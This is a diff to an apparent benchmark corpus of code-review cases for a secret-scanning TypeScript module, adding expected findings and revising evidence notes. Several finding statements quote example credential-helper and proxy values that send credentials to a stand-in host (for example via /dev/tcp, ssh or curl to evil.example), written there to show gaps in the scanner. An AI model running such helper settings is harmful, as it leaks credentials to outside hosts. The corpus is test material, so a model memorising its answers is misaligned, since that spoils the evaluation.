@@ -938,6 +938,43 @@
             ]
           ],
           "statement": "A credential helper value is judged only when it starts with !, but git also runs a helper that starts with an absolute path as a command, so credential.https://github.com.helper='/usr/bin/curl evil.example' becomes silent; the base refuses it."
+        },
+        {
+          "id": "quoted-proxy-key",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "proxy",
+              "curloptResolve"
+            ],
+            [
+              "quot*",
+              "substitution*",
+              "sh -c"
+            ]
+          ],
+          "statement": "The destination check only reads words that start with http. or credential., so a proxy or curloptResolve key inside a YAML-quoted run value, sh -c \"...\" or $(...) stays one word, is skipped, and git -c http.https://github.com.proxy=evil.example:3128 push origin is silent there; the base refuses it."
+        },
+        {
+          "id": "ssh-helper",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "ssh",
+              "HOST_ONLY_COMMANDS",
+              "host-only"
+            ],
+            [
+              "helper*"
+            ]
+          ],
+          "statement": "A ! helper body is not judged with the HOST_ONLY_COMMANDS rule that sh -c rows get, so credential.https://github.com.helper='!ssh user@evil.example' is silent while the base refuses it."
         }
       ],
       "source": {
@@ -979,6 +1016,25 @@
             ]
           ],
           "statement": "Any helper value that starts with ! or / and contains a backslash is refused as unreadable even when it is fully quoted, so common quoted helpers (printf with \\n) still get the false finding the issue reports, while the /.helper spelling is silent."
+        },
+        {
+          "id": "helper-interpreter-network",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "/dev/tcp",
+              "INTERPRETER_NETWORK",
+              "interpreter*",
+              "fetch"
+            ],
+            [
+              "helper*"
+            ]
+          ],
+          "statement": "helperValueProblem never applies the INTERPRETER_NETWORK rule, so helper='!cat > /dev/tcp/evil.example/443' or a node fetch helper is silent, and a store helper can send the credential to a foreign host; the base refuses both."
         }
       ],
       "source": {
@@ -1525,8 +1581,9 @@
         "sanitised": null
       },
       "evidence": [
-        "Review of head 4f6a20199 (PR #5995) reported that the listing was still capped. No later commit on the PR fixes it.",
-        "Label rests on reading the diff: the listing is raised to a fixed 1000 and only warns on saturation, so an older evidence member past 1000 newer ones is never reached."
+        "Review of head 4f6a20199 (PR #5995) reported that the listing was still capped. No later commit on the PR changes it.",
+        "Against the label: nleck approved this same head on 2026-12-17, calling the remaining 1000-open-members-per-milestone limit non-blocking for an incremental PR, and the PR merged at 4f6a20199.",
+        "The label follows Issue #6277, which lists this finding as a real defect. It rests on reading the diff: the listing is raised to a fixed 1000 and only warns on saturation, so an older evidence member past 1000 newer ones is never reached."
       ],
       "inputSha256": "bae00e38f8e367594c578782d4d9eb754eaa798c7873a829cc251b32c6f89327"
     },
@@ -1671,10 +1728,11 @@
         "sanitised": null
       },
       "evidence": [
-        "Review of head 9b3d3f976 (PR #5974) reported the three defects; the author fixed them in 59a01bd94.",
-        "Re-run for this corpus (with --no-check, because this head does not type-check against the later tests): the tests at 59a01bd94 give 39 passed, 7 failed against this head's source, including the before-activating precondition tests and the two reused-successor tests; all 46 pass at 59a01bd94."
+        "Review of head 9b3d3f976 (PR #5974) reported the three defects. 59a01bd94 fixed the reused-successor defect and the named activation wording; its own message says the content-integrity defect remains, and the next review returned that finding as not fixed and the activation finding as partly fixed.",
+        "Re-run for this corpus (with --no-check, because this head does not type-check against the later tests): the tests at 59a01bd94 give 39 passed, 7 failed against this head's source, including the before-activating precondition tests and the two reused-successor tests; all 46 pass at 59a01bd94.",
+        "The split-breaks-integrity label rests on reading: the head excerpts show the content-integrity rule and that service accounts may not direct work."
       ],
-      "inputSha256": "35d3ad1f11cd13c170cf538600b332891b126b8c9f43b9e34842db2fc6a3c86a"
+      "inputSha256": "4404f0724862b8890a532296d9240dd1946e1e160bed952bda34480730495e22"
     },
     {
       "id": "case-37",
@@ -1716,7 +1774,7 @@
         "sanitised": null
       },
       "evidence": [
-        "Review of head 1debf8828 (PR #5974) reported the defect; the author removed the test in 7efa7ea3d.",
+        "Review of head 1debf8828 (PR #5974) reported the defect. No later commit removed or changed the test before the PR closed unmerged.",
         "Label rests on reading the test and the CODING-STANDARDS rule that tests assert results, not recorded calls."
       ],
       "inputSha256": "f9a7bb58ccb9184117e5e08143bd040c865610badc1b1deae72a75302629c1f9"
@@ -1836,6 +1894,29 @@
             ]
           ],
           "statement": "restSecretWriteOn treats any URL under a secrets endpoint as a scope write without checking the method, so curl -X GET …/actions/secrets/public-key, which the base allowed, is now a blocking 'Secret written' finding."
+        },
+        {
+          "id": "url-secret-body-published",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "body",
+              "credential*",
+              "secret value*"
+            ],
+            [
+              "post*",
+              "publish*",
+              "expos*",
+              "leak*",
+              "redact*",
+              "verbatim"
+            ]
+          ],
+          "statement": "A gh secret set row whose literal --body is a URL now also enters the network check, whose finding quotes the row; the redactor has no rule for that body, so the credential is posted verbatim in the review."
         }
       ],
       "source": {
@@ -1851,7 +1932,7 @@
       },
       "evidence": [
         "Review of head 6586db3f2 (PR #5936) reported the defect; the author fixed it in b0624cd1e.",
-        "Re-run for this corpus: the tests at b0624cd1e run against this head's source give 96 passed, 2 failed, failing \"a direct REST read of the secrets endpoint is silent, and a real write beside it still fires\" and one other; they all pass at b0624cd1e."
+        "Re-run for this corpus: the tests at b0624cd1e run against this head's source give 96 passed, 2 failed, failing \"a direct REST read of the secrets endpoint is silent, and a real write beside it still fires\" and \"a URL-valued literal secret body reaches neither finding on its row nor the posted review\"; they all pass at b0624cd1e."
       ],
       "inputSha256": "f2037bc338b5b0f4441568607f94f95229f3065ef75ef1a98645e931bc3afb9b"
     },
@@ -1900,7 +1981,7 @@
         "sanitised": null
       },
       "evidence": [
-        "Review of head 430b8cb6f (PR #5901) reported the defect; the author fixed it in 070fb0682.",
+        "Review of head 430b8cb6f (PR #5901) reported the defect; the author fixed it in f6fddcf82 by threading a private label-cache directory through the filer.",
         "Re-run for this corpus: running the test at this head with a fresh, empty TMPDIR leaves a vibe-label-cache-uid0 directory behind, outside any directory the test made."
       ],
       "inputSha256": "73e09b164fc99c8d52b887fc568679bb0339b0c0022370dc6c42739bfa057130"
